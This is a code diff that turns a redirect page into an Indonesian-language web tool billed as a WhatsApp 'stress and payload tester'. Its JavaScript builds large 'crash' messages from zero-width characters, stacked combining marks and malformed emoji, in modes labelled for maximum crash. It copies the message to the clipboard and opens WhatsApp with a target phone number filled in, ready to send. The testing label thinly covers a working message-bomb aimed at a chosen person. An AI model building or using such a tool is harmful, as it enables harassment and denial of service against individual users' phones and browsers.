@@ -1,11 +1,264 @@
 <!DOCTYPE html>
-<html>
+<html lang="id">
 <head>
-    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=0">
-    <meta http-equiv="Refresh" content="0; url='https://example.com/'" />
-    <script>window.location.replace("https://example.com/");</script>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WhatsApp Stress & Beta Testing Tool</title>
+    <style>
+        :root {
+            --primary: #075e54;
+            --secondary: #128c7e;
+            --light: #ece5dd;
+            --dark: #0f141c;
+            --danger: #ff3b30;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: var(--dark);
+            color: #fff;
+            padding: 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 600px;
+            background: #1f2c34;
+            padding: 20px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+        }
+
+        h1 {
+            font-size: 1.5rem;
+            color: #25d366;
+            text-align: center;
+            margin-bottom: 10px;
+        }
+
+        .warning {
+            background: rgba(255, 59, 48, 0.2);
+            border-left: 4px solid var(--danger);
+            padding: 10px;
+            font-size: 0.85rem;
+            margin-bottom: 20px;
+            border-radius: 4px;
+        }
+
+        .form-group {
+            margin-bottom: 15px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 5px;
+            font-size: 0.9rem;
+            color: #8696a0;
+        }
+
+        input, select, textarea {
+            width: 100%;
+            padding: 10px;
+            background: #2a3942;
+            border: 1px solid #3f4851;
+            color: #fff;
+            border-radius: 6px;
+            font-size: 1rem;
+        }
+
+        textarea {
+            resize: vertical;
+            height: 80px;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 12px;
+            background: #25d366;
+            color: #000;
+            border: none;
+            font-weight: bold;
+            font-size: 1rem;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: 0.2s;
+            margin-top: 10px;
+        }
+
+        .btn:hover {
+            background: #20ba5a;
+        }
+
+        .btn-danger {
+            background: var(--danger);
+            color: #fff;
+        }
+
+        .btn-danger:hover {
+            background: #d32f2f;
+        }
+
+        .stats {
+            margin-top: 20px;
+            background: #111b21;
+            padding: 15px;
+            border-radius: 6px;
+            font-family: monospace;
+            font-size: 0.9rem;
+        }
+
+        .log-box {
+            margin-top: 15px;
+            height: 120px;
+            background: #0b141a;
+            border: 1px solid #222d34;
+            border-radius: 6px;
+            padding: 10px;
+            overflow-y: auto;
+            font-size: 0.8rem;
+            font-family: monospace;
+            color: #00ff66;
+        }
+    </style>
 </head>
-<body style="margin:0;padding:0;background-color:#ffffff;display:flex;justify-content:center;align-items:center;height:100vh;font-family:sans-serif;">
-    Redirecting...
+<body>
+
+    <div class="container">
+        <h1>WA Stress & Payload Tester</h1>
+        <div class="warning">
+            <strong>PERINGATAN:</strong> Alat ini menghasilkan payload teks padat, karakter zero-width, dan emoji anomali untuk tujuan pengujian performa aplikasi (Stress Testing). Dapat menyebabkan browser/aplikasi target mengalami lag berat.
+        </div>
+
+        <div class="form-group">
+            <label for="targetNumber">Nomor WhatsApp Target (Opsional untuk WA Direct)</label>
+            <input type="text" id="targetNumber" placeholder="Contoh: 628123456789">
+        </div>
+
+        <div class="form-group">
+            <label for="payloadType">Jenis Payload</label>
+            <select id="payloadType">
+                <option value="crash_text">Anomali Teks & Zero-Width (Lag Text)</option>
+                <option value="heavy_emoji">Emoji Unik & Rusak Massal</option>
+                <option value="mix_bomb">Kombinasi Ekstrem (Max Crash)</option>
+            </select>
+        </div>
+
+        <div class="form-group">
+            <label for="loopCount">Jumlah Pengulangan (Loop)</label>
+            <input type="number" id="loopCount" value="50" min="1" max="500">
+        </div>
+
+        <button class="id-btn btn" id="generateBtn">Generate & Salin Payload</button>
+        <button class="btn btn-danger" id="whatsappBtn" style="display:none;">Kirim via WhatsApp Web</button>
+
+        <div class="stats" id="statsDisplay">
+            Status: Siap<br>
+            Payload Size: 0 karakter
+        </div>
+
+        <div class="log-box" id="logBox">
+            [System] Menunggu aksi...
+        </div>
+    </div>
+
+    <script>
+        const zeroWidthChars = ['\u200B', '\u200C', '\u200D', '\uFEFF', '\u034F', '\u061C', '\u180E'];
+        const glitchChars = ['̸', '̢', '̧', '̨', '̴', '̵', '̶', '͘', '͡', '͞', '͂', '̓', '̈́', 'ͅ', '͆', '͇', '͈', '͉', '͍', '͎', '͓', '͔', '͕', '͖', '͙', '͚', '̣', '̤', '̥', '̦', '̩', '̪', '̫', '̬', '̭', '̮', '̯', '̰', '̱', '̲', '̳', '̹', '̺', '̻', '̼', 'ͅ', '͇', '͈', '͉', '͍', '͎', '͏', '͐', '͑', '͒', '͓', '͔', '͕', '͖', '͙', '͚'];
+        
+        // Emoji aneh, tidak terlihat, atau kombinasi modifier ekstrem
+        const weirdEmojis = ['\u{E007F}', '\u{E0020}', '፝֟', '', '𑂾𑂿', '؜؜؜', '𓀐𓂸', '🇦🇶🇿🇼', '🏴‍☠️', '🫥‍🫥', '👨‍👩‍👦‍👦‍', '🈲', '\u200E\u200F\u202A', '𐤀', '𐍯', '𐋴'];
+
+        function generatePayload(type, count) {
+            let result = "";
+            let baseString = "";
+
+            if (type === 'crash_text') {
+                baseString = "WA_STRESS_TEST_";
+                for (let i = 0; i < count; i++) {
+                    let chunk = baseString;
+                    for (let j = 0; j < 50; j++) {
+                        chunk += zeroWidthChars[Math.floor(Math.random() * zeroWidthChars.length)];
+                        chunk += glitchChars[Math.floor(Math.random() * glitchChars.length)];
+                    }
+                    result += chunk + "\n";
+                }
+            } else if (type === 'heavy_emoji') {
+                for (let i = 0; i < count; i++) {
+                    let chunk = "";
+                    for (let j = 0; j < 40; j++) {
+                        chunk += weirdEmojis[Math.floor(Math.random() * weirdEmojis.length)];
+                    }
+                    result += chunk + " ";
+                }
+            } else if (type === 'mix_bomb') {
+                for (let i = 0; i < count; i++) {
+                    let chunk = "CRASH_PAYLOAD_";
+                    for (let j = 0.5; j < 30; j++) {
+                        chunk += zeroWidthChars[Math.floor(Math.random() * zeroWidthChars.length)];
+                        chunk += glitchChars[Math.floor(Math.random() * glitchChars.length)];
+                        chunk += weirdEmojis[Math.floor(Math.random() * weirdEmojis.length)];
+                    }
+                    result += chunk + "\n";
+                }
+            }
+            return result;
+        }
+
+        const generateBtn = document.getElementById('generateBtn');
+        const whatsappBtn = document.getElementById('whatsappBtn');
+        const logBox = document.getElementById('logBox');
+        const statsDisplay = document.getElementById('statsDisplay');
+
+        let generatedText = "";
+
+        generateBtn.addEventListener('click', () => {
+            const type = document.getElementById('payloadType').value;
+            const count = parseInt(document.getElementById('loopCount').value) || 10;
+            
+            logBox.innerHTML += `<br>[System] Menghasilkan payload (${type}) sebanyak ${count}x...`;
+            
+            setTimeout(() => {
+                generatedText = generatePayload(type, count);
+                const size = new Blob([generatedText]).size;
+                
+                statsDisplay.innerHTML = `Status: Berhasil di-generate<br>Payload Size: ${size} Bytes (~${(size/1024).toFixed(2)} KB)`;
+                logBox.innerHTML += `<br>[System] Payload selesai. Ukuran: ${size} bytes.`;
+                logBox.scrollTop = logBox.scrollHeight;
+
+                // Salin ke clipboard otomatis
+                navigator.clipboard.writeText(generatedText).then(() => {
+                    logBox.innerHTML += `<br>[System] Berhasil disalin ke Clipboard!`;
+                }).catch(err => {
+                    logBox.innerHTML += `<br>[Error] Gagal menyalin ke clipboard: ${err}`;
+                });
+
+                whatsappBtn.style.display = 'block';
+            }, 100);
+        });
+
+        whatsappBtn.addEventListener('click', () => {
+            const target = document.getElementById('targetNumber').value.trim();
+            // Encode teks untuk URL WhatsApp
+            const encodedText = encodeURIComponent(generatedText);
+            
+            let url = `https://api.whatsapp.com/send?text=${encodedText}`;
+            if (target) {
+                url = `https://api.whatsapp.com/send?phone=${target}&text=${encodedText}`;
+            }
+
+            logBox.innerHTML += `<br>[System] Membuka WhatsApp Web...`;
+            window.open(url, '_blank');
+        });
+    </script>
 </body>
 </html>
